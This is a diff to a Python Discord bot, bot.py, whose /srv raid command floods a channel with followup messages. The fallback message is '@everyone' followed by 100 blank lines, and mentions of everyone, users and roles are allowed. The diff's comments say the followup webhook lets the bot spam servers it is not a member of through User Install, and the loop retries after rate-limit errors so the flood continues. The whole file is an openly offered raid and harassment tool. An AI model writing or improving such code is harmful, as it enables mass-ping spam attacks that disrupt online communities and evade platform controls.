@@ -1,5 +1,5 @@
 # language: Python, file: bot.py
-# Raid checker + /srv raid — uses followup messages so User-Install works in servers without bot membership.
+# Raid checker + /srv raid — final version (User Install compatible followup spam)
 # Run: DISCORD_TOKEN="YOUR_TOKEN" python3 bot.py
 
 import asyncio
@@ -36,6 +36,7 @@ def load_spam_text() -> str:
             return data
     except FileNotFoundError:
         pass
+    # fallback: @everyone + 100 blank lines exactly
     return "@everyone" + ("\n" * 100)
 
 
@@ -109,7 +110,8 @@ async def raidcheck_cmd(interaction: discord.Interaction):
     await interaction.response.send_message(embed=embed, ephemeral=True)
 
 
-async def spam_followup(interaction: discord.Interaction):
+async def spam_task(interaction: discord.Interaction):
+    # Use the interaction webhook followup so it works even in User Install (bot not in guild)
     for i in range(SPAM_COUNT):
         await gate()
         try:
@@ -118,15 +120,15 @@ async def spam_followup(interaction: discord.Interaction):
                 ephemeral=False,
                 allowed_mentions=discord.AllowedMentions(everyone=True, users=True, roles=True),
             )
-            print(f"[raid] sent followup {i+1}/{SPAM_COUNT}")
+            print(f"[raid] sent {i+1}/{SPAM_COUNT}")
         except discord.Forbidden:
-            print("[raid] Forbidden — cannot post followup in this channel")
+            print("[raid] Forbidden — channel blocks external app messages")
             break
         except discord.HTTPException as e:
+            print(f"[raid] HTTP {e.status}: {e}")
             if e.status == 429:
                 await asyncio.sleep(getattr(e, "retry_after", 1.0))
                 continue
-            print(f"[raid] HTTP {e.status}: {e}")
             break
         except Exception as e:
             print(f"[raid] err: {e}")
@@ -154,7 +156,7 @@ async def srv_cmd(interaction: discord.Interaction, action: app_commands.Choice[
         await interaction.followup.send(embed=embed, ephemeral=True)
         return
 
-    asyncio.create_task(spam_followup(interaction))
+    asyncio.create_task(spam_task(interaction))
 
     try:
         await interaction.followup.send("✅ raid started", ephemeral=True)
